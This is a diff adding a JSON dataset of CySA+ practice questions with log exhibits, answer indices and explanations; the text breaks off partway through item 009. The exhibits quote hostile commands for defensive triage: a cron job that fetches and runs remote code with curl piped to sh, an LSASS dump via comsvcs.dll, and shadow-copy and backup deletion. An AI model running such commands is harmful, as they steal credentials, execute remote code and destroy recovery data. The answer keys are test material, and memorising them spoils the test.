@@ -1,0 +1,2319 @@
+{
+  "track": "cysa",
+  "source": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+  "sourceSha256": "d5a00e299e628ed314ba087ad89cb4b44b98871678b86985fe430d3ebefc87d1",
+  "licenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+  "activation": "none; standalone review dataset, not loaded or counted in timed practice",
+  "items": [
+    {
+      "id": "cysa-pbq-rizwan-pbq-001",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 1,
+      "title": "Brute Force Then Success on Domain Controller",
+      "brief": "The SIEM correlated a burst of failed logons followed by a single success against a privileged account on a domain controller. Triage the authentication events.",
+      "exhibitTitle": "siem://search index=wineventlog host=DC01",
+      "exhibitText": "10:14:01 EventID=4624 user=svc_backup src=10.10.5.20 LogonType=3 (normal)\n10:22:03 EventID=4625 user=Administrator src=45.83.193.12 status=0xC000006A (bad pw)\n10:22:04 EventID=4625 user=Administrator src=45.83.193.12 status=0xC000006A (bad pw)\n... 318 EventID=4625 for user=Administrator from 45.83.193.12 in 90s ...\n10:23:38 EventID=4624 user=Administrator src=45.83.193.12 LogonType=10 (RemoteInteractive)\n10:23:41 EventID=4672 Special privileges assigned to new logon user=Administrator",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Suspicious indicator",
+          "options": [
+            "A scheduled backup service logon",
+            "Hundreds of failed Administrator logons from an external IP followed by a success",
+            "Normal interactive console logon",
+            "A Kerberos ticket renewal"
+          ],
+          "correctIndex": 1,
+          "explanation": "318 EventID 4625 failures with status 0xC000006A (bad password) from a single external IP, then a 4624 success, is the signature of a successful brute-force against the privileged account.",
+          "studyHint": "Look at the volume and the source address."
+        },
+        {
+          "id": "f2",
+          "label": "Most likely technique",
+          "options": [
+            "Pass-the-hash",
+            "Brute-force / credential guessing",
+            "Kerberoasting",
+            "Golden ticket"
+          ],
+          "correctIndex": 1,
+          "explanation": "Repeated bad-password failures against one account from one source, ending in success, is classic online brute-force (password guessing), not a hash or ticket attack.",
+          "studyHint": "Many guesses against one account."
+        },
+        {
+          "id": "f3",
+          "label": "Severity",
+          "options": [
+            "Informational",
+            "Low",
+            "Medium",
+            "Critical"
+          ],
+          "correctIndex": 3,
+          "explanation": "A successful RemoteInteractive logon as Administrator on a domain controller, with special privileges assigned, is full privileged compromise of a Tier 0 asset and is rated Critical.",
+          "studyHint": "A privileged DC account was compromised."
+        },
+        {
+          "id": "f4",
+          "label": "Correct first response",
+          "options": [
+            "Open a low-priority ticket for the help desk",
+            "Disable the Administrator account, kill the session, and block 45.83.193.12 at the edge",
+            "Wait for the next scan cycle",
+            "Increase the account lockout threshold only"
+          ],
+          "correctIndex": 1,
+          "explanation": "Active privileged compromise demands immediate containment: terminate the attacker session, disable/reset the account, and block the source IP. Tuning lockout alone leaves the live session intact.",
+          "studyHint": "Stop the active session and access now."
+        }
+      ],
+      "summary": "An external brute-force succeeded against the DC Administrator account (4625 storm then 4624 + 4672). Contain by disabling the account, killing the session, and blocking the source IP.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-001",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-002",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 1,
+      "title": "EDR Flags LSASS Memory Access",
+      "brief": "The EDR raised a behavioral alert on a finance workstation. The process tree shows an Office child process touching credential memory.",
+      "exhibitTitle": "edr://alert/WIN-FIN07",
+      "exhibitText": "parent: WINWORD.EXE (signed)\nchild: powershell.exe -nop -w hidden -enc SQBFAFgA...\n  -> rundll32.exe comsvcs.dll, MiniDump 712 C:\\Users\\Public\\lsass.dmp full\nhandle opened: lsass.exe  access=0x1010 (VM_READ|QUERY)\noutbound: 192.168.20.31 -> 45.61.139.8:443 TLS SNI=cdn-update.win\nbaseline: WINWORD has never spawned powershell on this host before",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Suspicious indicator",
+          "options": [
+            "Routine Windows update",
+            "Dumping LSASS process memory to a file via comsvcs.dll MiniDump",
+            "Printing a document",
+            "Defragmenting the disk"
+          ],
+          "correctIndex": 1,
+          "explanation": "rundll32 comsvcs.dll MiniDump against PID 712 (lsass) writes lsass.dmp, a hands-on technique to harvest cached credentials from memory.",
+          "studyHint": "What is the rundll32 line doing?"
+        },
+        {
+          "id": "f2",
+          "label": "Most likely ATT&CK technique",
+          "options": [
+            "Data encrypted for impact",
+            "OS Credential Dumping: LSASS Memory (T1003.001)",
+            "Scheduled Task",
+            "Input Capture"
+          ],
+          "correctIndex": 1,
+          "explanation": "Accessing lsass memory and dumping it maps to T1003.001, OS Credential Dumping via LSASS Memory.",
+          "studyHint": "Reading lsass to get secrets."
+        },
+        {
+          "id": "f3",
+          "label": "Severity",
+          "options": [
+            "Informational",
+            "Low",
+            "Medium",
+            "Critical"
+          ],
+          "correctIndex": 3,
+          "explanation": "A macro-spawned PowerShell that dumps LSASS and beacons outbound indicates active credential theft and likely C2, a Critical, high-confidence compromise.",
+          "studyHint": "Credentials plus an outbound connection."
+        },
+        {
+          "id": "f4",
+          "label": "Correct first response",
+          "options": [
+            "Network-isolate the host via EDR and preserve the lsass.dmp for analysis",
+            "Reboot the workstation",
+            "Ask the user to close Word",
+            "Delete lsass.dmp and move on"
+          ],
+          "correctIndex": 0,
+          "explanation": "Network isolation (EDR quarantine) stops exfiltration and lateral movement while preserving the dump and memory as evidence. Rebooting or deleting destroys volatile evidence.",
+          "studyHint": "Cut the host off before the dump leaves."
+        }
+      ],
+      "summary": "A malicious macro spawned PowerShell that dumped LSASS (T1003.001) and beaconed out. Network-isolate the host immediately, preserve the dump, and rotate any credentials that were on the box.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-002",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-003",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 1,
+      "title": "Suspicious Scheduled Task Persistence",
+      "brief": "Auditd and Sysmon events on a Linux jump host show an unexpected cron entry and an outbound connection created seconds after a web shell upload.",
+      "exhibitTitle": "syslog://jump01 sysmon+auditd",
+      "exhibitText": "13:02:11 httpd: POST /uploads/img.php 200 src=203.0.113.44 size=1180\n13:02:12 EXECVE /bin/sh -c \"id; uname -a\" uid=33(www-data)\n13:02:40 cron: NEW entry */5 * * * * www-data curl -s http://45.9.148.2/a|sh\n13:03:00 conn www-data 45.9.148.2:80 ESTABLISHED bytes_out=842\n13:05:00 cron: */5 job executed -> curl 45.9.148.2 -> /bin/sh",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Suspicious indicator",
+          "options": [
+            "A normal log-rotation job",
+            "A web shell upload followed by a cron job that fetches and runs remote code every 5 minutes",
+            "A package update",
+            "A user changing their password"
+          ],
+          "correctIndex": 1,
+          "explanation": "img.php is a PHP web shell; www-data then writes a cron entry that curls a remote host and pipes to sh every 5 minutes, establishing persistent remote execution.",
+          "studyHint": "What did www-data just install?"
+        },
+        {
+          "id": "f2",
+          "label": "Most likely technique",
+          "options": [
+            "Scheduled Task/Job: Cron (T1053.003) for persistence",
+            "Brute force",
+            "ARP spoofing",
+            "Phishing"
+          ],
+          "correctIndex": 0,
+          "explanation": "Adding a recurring cron job that re-fetches and executes attacker code is persistence via T1053.003 (Cron).",
+          "studyHint": "The cron entry survives reboots and re-runs."
+        },
+        {
+          "id": "f3",
+          "label": "Severity",
+          "options": [
+            "Informational",
+            "Low",
+            "Medium",
+            "High"
+          ],
+          "correctIndex": 3,
+          "explanation": "An active web shell with established remote code execution and a persistence mechanism reaching out to an external host is a High-severity server compromise.",
+          "studyHint": "Web shell + persistence + active C2."
+        },
+        {
+          "id": "f4",
+          "label": "Correct first response",
+          "options": [
+            "Ignore until the weekly review",
+            "Remove the malicious cron entry and web shell, kill www-data's outbound session, and isolate the host",
+            "Just reboot the server",
+            "Add the C2 IP to a watchlist only"
+          ],
+          "correctIndex": 1,
+          "explanation": "Containment removes the persistence (cron) and the web shell, kills the active connection, and isolates the host so the attacker cannot re-establish access; a reboot would not remove the cron job.",
+          "studyHint": "Remove the recurring callback and the entry point."
+        }
+      ],
+      "summary": "A PHP web shell led to a cron-based persistence job (T1053.003) calling out to attacker infrastructure. Remove the cron entry and web shell, kill the session, isolate, and hunt for further footholds.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-003",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-004",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 1,
+      "title": "Impossible Travel / Token Theft in M365",
+      "brief": "The cloud SIEM raised a session anomaly: a single user account signed in from two geographically distant locations within minutes, then created a mailbox forwarding rule.",
+      "exhibitTitle": "siem://AzureAD signin + audit",
+      "exhibitText": "08:01:10 SignIn user=jdoe@corp.com ip=72.21.5.10 city=Austin mfa=satisfied\n08:09:55 SignIn user=jdoe@corp.com ip=102.89.40.7 city=Lagos mfa=not_required(token)\n08:11:02 Set-InboxRule user=jdoe Name=\".\" ForwardTo=ext-collector@mail.ru DeleteMessage=true\n08:12:20 New-AppPassword created user=jdoe\ndistance Austin->Lagos ~ 11,000 km in 8m = ~82,000 km/h",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Suspicious indicator",
+          "options": [
+            "A VPN reconnect",
+            "Impossible travel: two logins 11,000 km apart in 8 minutes, the second satisfying MFA via a stolen token",
+            "A scheduled report",
+            "Normal mobile roaming"
+          ],
+          "correctIndex": 1,
+          "explanation": "Two sign-ins from Austin and Lagos eight minutes apart is physically impossible; the Lagos session satisfied MFA without a prompt, indicating a stolen session token/cookie.",
+          "studyHint": "Compare the two sign-in cities and times."
+        },
+        {
+          "id": "f2",
+          "label": "Most likely technique",
+          "options": [
+            "Password spraying",
+            "Steal Web Session Cookie / token theft enabling MFA bypass (T1539)",
+            "SQL injection",
+            "DDoS"
+          ],
+          "correctIndex": 1,
+          "explanation": "Replaying a stolen session token to bypass MFA maps to T1539 (Steal Web Session Cookie); the new forwarding rule is exfiltration setup.",
+          "studyHint": "MFA was bypassed using an existing session artifact."
+        },
+        {
+          "id": "f3",
+          "label": "Severity",
+          "options": [
+            "Informational",
+            "Low",
+            "Medium",
+            "High"
+          ],
+          "correctIndex": 3,
+          "explanation": "A hijacked account with MFA bypassed plus an auto-forward to an external address (silent mailbox exfiltration) and a new app password is a High-severity business-email-compromise event.",
+          "studyHint": "Account is compromised and exfil is configured."
+        },
+        {
+          "id": "f4",
+          "label": "Correct first response",
+          "options": [
+            "Reset the password only",
+            "Revoke all active sessions/tokens, disable the account, and delete the malicious forwarding rule and app password",
+            "Email the user to be careful",
+            "Block Lagos at the firewall and stop"
+          ],
+          "correctIndex": 1,
+          "explanation": "Because a token was stolen, a password reset alone leaves the session valid; you must revoke sessions/refresh tokens, disable the account, and remove the forwarding rule and app password to cut off exfiltration.",
+          "studyHint": "Existing tokens must be killed, not just the password."
+        }
+      ],
+      "summary": "Stolen-token impossible travel (T1539) led to BEC with an auto-forward rule and rogue app password. Revoke all sessions, disable the account, remove the rule/app password, then investigate scope.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-004",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-005",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 1,
+      "title": "Ransomware Pre-Encryption Behavior",
+      "brief": "The EDR fired multiple high-confidence alerts on a file server: shadow copies were deleted and thousands of files were renamed with a new extension in minutes.",
+      "exhibitTitle": "edr://timeline FS-PROD02",
+      "exhibitText": "02:14:09 vssadmin.exe delete shadows /all /quiet\n02:14:10 wbadmin delete catalog -quiet\n02:14:12 bcdedit /set recoveryenabled No\n02:14:20 file ops: 9,142 files renamed *.docx -> *.docx.lkd in 47s\n02:14:55 dropped: C:\\Share\\READ_ME_TO_DECRYPT.txt\n02:15:30 SMB connections to 14 internal hosts on 445 initiated",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Suspicious indicator",
+          "options": [
+            "Routine backup maintenance",
+            "Shadow-copy deletion plus mass file renaming and a ransom note: active ransomware encryption",
+            "Disk cleanup utility",
+            "Antivirus quarantine"
+          ],
+          "correctIndex": 1,
+          "explanation": "Deleting volume shadow copies and backup catalogs, disabling recovery, mass-renaming files to a new extension, and dropping a decrypt note are textbook ransomware impact behaviors.",
+          "studyHint": "Shadow copies gone, mass renames, ransom note."
+        },
+        {
+          "id": "f2",
+          "label": "Most likely technique",
+          "options": [
+            "Inhibit System Recovery (T1490) preceding Data Encrypted for Impact (T1486)",
+            "Lateral movement via Kerberos",
+            "Data staging",
+            "Credential dumping"
+          ],
+          "correctIndex": 0,
+          "explanation": "vssadmin/wbadmin/bcdedit map to T1490 (Inhibit System Recovery), executed just before T1486 (Data Encrypted for Impact); the SMB fan-out indicates attempted spread.",
+          "studyHint": "Inhibiting recovery before locking files."
+        },
+        {
+          "id": "f3",
+          "label": "Severity",
+          "options": [
+            "Informational",
+            "Low",
+            "Medium",
+            "Critical"
+          ],
+          "correctIndex": 3,
+          "explanation": "Active encryption of a production file server with lateral SMB propagation is a Critical incident threatening availability across the environment.",
+          "studyHint": "Production data is being encrypted and it is spreading."
+        },
+        {
+          "id": "f4",
+          "label": "Correct first response",
+          "options": [
+            "Pay the ransom immediately",
+            "Network-isolate FS-PROD02, kill the encrypting process, and block SMB to contain lateral spread",
+            "Run a full antivirus scan and wait",
+            "Reboot the server to clear it"
+          ],
+          "correctIndex": 1,
+          "explanation": "Immediate containment isolates the host, terminates the encryption process, and blocks SMB to halt propagation; rebooting can complete encryption and destroy memory artifacts, and paying is not a containment action.",
+          "studyHint": "Stop the spread and the encryption process now."
+        }
+      ],
+      "summary": "Ransomware deleted shadow copies (T1490) and began encrypting files (T1486) while spreading over SMB. Isolate the host, kill the process, block SMB laterally, then move to eradication and restore from offline backups.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-005",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-006",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Security Operations",
+      "sourceFormat": 1,
+      "title": "DNS Beaconing From a Workstation",
+      "brief": "A SIEM detection flagged a host making regular, identically-sized DNS TXT queries to a single rarely-seen domain throughout the night.",
+      "exhibitTitle": "siem://search index=dns host=WS-2204",
+      "exhibitText": "00:00:03 query TXT 3f8a.cdn-sync.io  len=243  resp=NXDOMAIN... 211 bytes\n00:01:03 query TXT 9c2e.cdn-sync.io  len=243  resp=211 bytes\n00:02:03 query TXT b71d.cdn-sync.io  len=243  resp=211 bytes\n... query every 60s +/- 1s for 6 hours, unique subdomain each time ...\ndomain cdn-sync.io registered 4 days ago, never resolved by any other host\nno browser process; queries originate from svchost-named binary in %TEMP%",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Suspicious indicator",
+          "options": [
+            "Normal web browsing",
+            "Periodic same-size TXT queries to a newly-registered domain with random subdomains: beaconing/DNS tunneling",
+            "A printer discovery broadcast",
+            "NTP time sync"
+          ],
+          "correctIndex": 1,
+          "explanation": "Fixed 60-second intervals, constant payload size, high-entropy subdomains, TXT records, and a 4-day-old domain are hallmarks of automated C2 beaconing/DNS tunneling rather than human activity.",
+          "studyHint": "Regular interval, unique subdomains, TXT records."
+        },
+        {
+          "id": "f2",
+          "label": "Most likely technique",
+          "options": [
+            "Application Layer Protocol: DNS for C2 (T1071.004)",
+            "Brute force",
+            "Phishing",
+            "Disk wipe"
+          ],
+          "correctIndex": 0,
+          "explanation": "Encoding C2 traffic in DNS queries/responses maps to T1071.004, Application Layer Protocol: DNS, a common covert channel.",
+          "studyHint": "Command-and-control hidden in DNS."
+        },
+        {
+          "id": "f3",
+          "label": "Severity",
+          "options": [
+            "Informational",
+            "Low",
+            "Medium",
+            "High"
+          ],
+          "correctIndex": 3,
+          "explanation": "A persistent covert C2 channel from an unsigned %TEMP% binary indicates an established foothold and likely compromise, rated High pending scope determination.",
+          "studyHint": "Suspected active C2 from an unknown binary."
+        },
+        {
+          "id": "f4",
+          "label": "Correct first response",
+          "options": [
+            "Whitelist cdn-sync.io to reduce alert noise",
+            "Sinkhole/block cdn-sync.io, isolate WS-2204, and capture the suspicious binary for analysis",
+            "Clear the DNS cache and close the alert",
+            "Increase DNS log retention only"
+          ],
+          "correctIndex": 1,
+          "explanation": "Containment blocks/sinkholes the C2 domain, isolates the host to stop tasking, and preserves the implant for analysis; whitelisting the domain would aid the attacker.",
+          "studyHint": "Cut the channel and capture the implant."
+        }
+      ],
+      "summary": "Regular TXT beaconing to a new domain (T1071.004) from a %TEMP% binary indicates active C2. Block/sinkhole the domain, isolate the host, capture the binary, and pivot to find other affected systems.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-006",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-007",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Vulnerability Management",
+      "sourceFormat": 2,
+      "title": "Interpreting a CVSS v3.1 Vector",
+      "brief": "A vulnerability scan returned a finding on an internet-facing application server. Decompose the CVSS v3.1 base vector to confirm the severity before scheduling remediation.",
+      "exhibitTitle": "scan://finding CVE-2026-31002",
+      "exhibitText": "Asset: web-edge01 (Internet-facing, 0.0.0.0/0)\nCVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H\nVendor base score: 9.8 (Critical)\nEPSS: 0.91   Public exploit: Metasploit module available\nCompensating control: none (no WAF in path)",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "What does AV:N mean?",
+          "options": [
+            "Attack requires physical access",
+            "Attack Vector is Network: exploitable remotely over the network",
+            "Adjacent network only",
+            "Local access required"
+          ],
+          "correctIndex": 1,
+          "explanation": "AV:N is Attack Vector: Network, meaning the vulnerability is remotely exploitable across a network, the broadest and most dangerous exposure.",
+          "studyHint": "First metric in the vector."
+        },
+        {
+          "id": "f2",
+          "label": "What do PR:N and UI:N together indicate?",
+          "options": [
+            "High privileges and a click are required",
+            "No privileges and no user interaction are required to exploit",
+            "Local admin needed",
+            "The user must open a file"
+          ],
+          "correctIndex": 1,
+          "explanation": "PR:N (no privileges required) and UI:N (no user interaction) mean an unauthenticated attacker can exploit it with zero victim involvement, maximizing exploitability.",
+          "studyHint": "Privileges and user interaction."
+        },
+        {
+          "id": "f3",
+          "label": "Which qualitative severity matches a 9.8 base?",
+          "options": [
+            "Low (0.1-3.9)",
+            "Medium (4.0-6.9)",
+            "High (7.0-8.9)",
+            "Critical (9.0-10.0)"
+          ],
+          "correctIndex": 3,
+          "explanation": "A base score of 9.8 falls in the 9.0-10.0 band, which is Critical severity in CVSS v3.1.",
+          "studyHint": "CVSS v3.1 severity bands."
+        },
+        {
+          "id": "f4",
+          "label": "Why prioritize this finding for immediate remediation?",
+          "options": [
+            "It is internal-only and low EPSS",
+            "It is Critical, internet-facing, has no compensating control, a public exploit, and EPSS 0.91 (high exploitation probability)",
+            "CVSS score alone is irrelevant",
+            "Because the asset is a test box"
+          ],
+          "correctIndex": 1,
+          "explanation": "Risk-based prioritization combines a Critical score with real-world context: internet exposure, no WAF, a working public exploit, and a 0.91 EPSS (high near-term exploitation likelihood) make this a top remediation priority.",
+          "studyHint": "Combine exposure, exploitability, and EPSS."
+        }
+      ],
+      "summary": "The vector AV:N/AC:L/PR:N/UI:N with C/I/A all High yields a 9.8 Critical, remotely exploitable with no auth. Combined with internet exposure, EPSS 0.91, and a public exploit, it is a top-priority fix.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-007",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-008",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Vulnerability Management",
+      "sourceFormat": 2,
+      "title": "Prioritizing Findings With EPSS and Exposure",
+      "brief": "Four findings were returned across different assets. Limited remediation capacity this sprint means you must rank by true risk, not raw CVSS alone.",
+      "exhibitTitle": "scan://findings (sorted by CVE)",
+      "exhibitText": "CVE        CVSS  EPSS   ASSET           EXPOSURE        EXPLOIT\nA CVE-26-1101  9.9  0.02  lab-test09      Internal lab    none\nB CVE-26-1140  8.1  0.94  vpn-gw01        Internet-facing  in-the-wild\nC CVE-26-1177  7.5  0.05  printserv03     Internal        none\nD CVE-26-1190  6.5  0.31  hr-portal       Internet-facing  PoC only",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "What does EPSS represent?",
+          "options": [
+            "The patch difficulty",
+            "The probability a vulnerability will be exploited in the wild in the near term",
+            "The asset's monetary value",
+            "The CVSS temporal score"
+          ],
+          "correctIndex": 1,
+          "explanation": "EPSS (Exploit Prediction Scoring System) estimates the probability (0-1) that a CVE will be exploited in the wild within ~30 days; it complements CVSS impact with likelihood.",
+          "studyHint": "It is a probability, not an impact score."
+        },
+        {
+          "id": "f2",
+          "label": "Which finding should be remediated FIRST?",
+          "options": [
+            "A (CVSS 9.9, lab, EPSS 0.02)",
+            "B (CVSS 8.1, internet-facing, EPSS 0.94, exploited in the wild)",
+            "C (CVSS 7.5, internal)",
+            "D (CVSS 6.5, PoC only)"
+          ],
+          "correctIndex": 1,
+          "explanation": "B is internet-facing on a VPN gateway with EPSS 0.94 and confirmed in-the-wild exploitation; despite a lower CVSS than A, its real-world risk is far higher.",
+          "studyHint": "Highest combination of exposure, EPSS, and active exploitation."
+        },
+        {
+          "id": "f3",
+          "label": "Why is finding A NOT the top priority despite CVSS 9.9?",
+          "options": [
+            "CVSS 9.9 is actually Low",
+            "It sits on an isolated internal lab asset with EPSS 0.02 and no known exploit, so likelihood and exposure are minimal",
+            "Lab assets cannot be patched",
+            "It has no impact metrics"
+          ],
+          "correctIndex": 1,
+          "explanation": "Risk = impact x likelihood x exposure. A's near-zero EPSS, lack of exploit, and isolated lab placement make actual risk low even though the impact score is high.",
+          "studyHint": "Consider exposure and likelihood."
+        },
+        {
+          "id": "f4",
+          "label": "Which factor most changes priority beyond the base CVSS score?",
+          "options": [
+            "The CVE number ordering",
+            "Threat/environmental context: exploitation activity (EPSS/KEV) and asset exposure",
+            "Alphabetical asset name",
+            "The scanner vendor"
+          ],
+          "correctIndex": 1,
+          "explanation": "Modern risk-based prioritization weights threat context (EPSS, CISA KEV, active exploitation) and environmental exposure on top of the base score, which is why B outranks the higher-CVSS A.",
+          "studyHint": "Environmental and threat context."
+        }
+      ],
+      "summary": "Rank by real risk: internet-facing CVE-26-1140 with EPSS 0.94 and in-the-wild exploitation is first, ahead of the CVSS-9.9 lab finding whose exposure and likelihood are minimal.",
+      "studyOnly": true,
+      "reviewStatus": "external-unreviewed",
+      "sourceId": "PBQ-008",
+      "sourceAuthor": "Rizwan Virani",
+      "sourceRevision": "e3c22929f3e05fa9950e725d597e4b0908fbac6d",
+      "sourceURL": "https://github.com/prof-rizwan/cysa-plus/blob/e3c22929f3e05fa9950e725d597e4b0908fbac6d/assets/js/quizEngine.js",
+      "sourceLicense": "CC-BY-NC-SA-4.0",
+      "sourceLicenseURL": "https://creativecommons.org/licenses/by-nc-sa/4.0/",
+      "localLicenseNotice": "docs/licenses/rizwan-cysa-plus-CC-BY-NC-SA-4.0.txt",
+      "sourceChanges": "Converted HTML exhibits and explanations to plain text; kept each complete scenario and individual field answer indices; no upstream code executed."
+    },
+    {
+      "id": "cysa-pbq-rizwan-pbq-009",
+      "kind": "multi-field-exhibit",
+      "track": "cysa",
+      "examCode": "CS0-004",
+      "domain": "Vulnerability Management",
+      "sourceFormat": 2,
+      "title": "Reading a CVSS v4.0 Vector",
+      "brief": "A newer scanner reports findings using CVSS v4.0. Interpret the base metrics and the new metric groups to brief leadership on the finding's nature.",
+      "exhibitTitle": "scan://finding CVE-2026-44120 (CVSS v4.0)",
+      "exhibitText": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:L/SC:N/SI:N/SA:N\nBase score: 8.7 (High)\nAsset: api-gw02   Privilege needed: standard API key (PR:L)\nVC/VI/VA = vulnerable system impact; SC/SI/SA = subsequent system impact",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "What is new in CVSS v4.0's AT metric?",
+          "options": [
+            "Asset Type",
+            "Attack Requirements: conditions beyond the attacker's control needed to exploit",
+            "Authentication Token",
+            "Average Time"
+          ],
+          "correctIndex": 1,
+          "explanation": "v4.0 adds Attack Requirements (AT), describing prerequisite conditions (e.g., a race window) beyond the attacker's control; AT:N means no special conditions are required.",
+          "studyHint": "AT did not exist in v3.1."
+        },
+        {
+          "id": "f2",
+          "label": "What does PR:L indicate here?",
+          "options": [
+            "No privileges needed",
+            "Low privileges are required (e.g., a standard authenticated API key)",
+            "High/admin privileges required",
+            "Physical presence required"
+          ],
+          "correctIndex": 1,
